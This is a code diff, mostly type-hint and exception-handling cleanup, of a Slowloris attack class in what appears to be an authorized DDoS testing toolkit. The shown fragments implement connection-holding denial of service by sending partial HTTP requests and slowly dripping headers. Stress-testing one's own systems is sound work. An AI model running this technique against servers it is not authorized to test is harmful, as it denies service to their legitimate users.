@@ -4,7 +4,7 @@ import asyncio
 import random
 import ssl
 import time
-from typing import Any, Optional
+from typing import Any
 from urllib.parse import urlsplit
 
 from attack.base import BaseAttacker
@@ -16,8 +16,8 @@ class SlowlorisAttack(BaseAttacker):
 
     async def run(
         self,
-        target: str,
-        port: Optional[int] = None,
+        target: str = "",
+        port: int | None = None,
         connections: int = 20,
         rate: int = 10,
         timeout: float = 120,
@@ -39,7 +39,7 @@ class SlowlorisAttack(BaseAttacker):
 
         async def hold_connection(index: int) -> None:
             opened = time.monotonic()
-            writer: Optional[asyncio.StreamWriter] = None
+            writer: asyncio.StreamWriter | None = None
             try:
                 reader, writer = await asyncio.wait_for(
                     asyncio.open_connection(
@@ -52,12 +52,12 @@ class SlowlorisAttack(BaseAttacker):
                 )
                 # Deliberately omit the final blank line. This is an actual partial
                 # request, not a slow response reader.
+                assert writer is not None
                 initial = (
                     f"GET {path} HTTP/1.1\r\n"
                     f"Host: {host}\r\n"
                     "User-Agent: ddos-toolkit-authorized-slow-test/2\r\n"
-                    "Accept: */*\r\n"
-                    + (f"X-DDoS-Run-ID: {run_id}\r\n" if run_id else "")
+                    "Accept: */*\r\n" + (f"X-DDoS-Run-ID: {run_id}\r\n" if run_id else "")
                 ).encode()
                 writer.write(initial)
                 await writer.drain()
@@ -73,7 +73,7 @@ class SlowlorisAttack(BaseAttacker):
                     self.session.stats.bytes_sent += len(header)
                     await asyncio.sleep(header_interval)
                 self.session.stats.passed_count += 1
-            except asyncio.TimeoutError:
+            except TimeoutError:
                 self.session.stats.errors += 1
                 error_types["timeout"] = error_types.get("timeout", 0) + 1
             except (ConnectionError, OSError, ssl.SSLError) as exc:
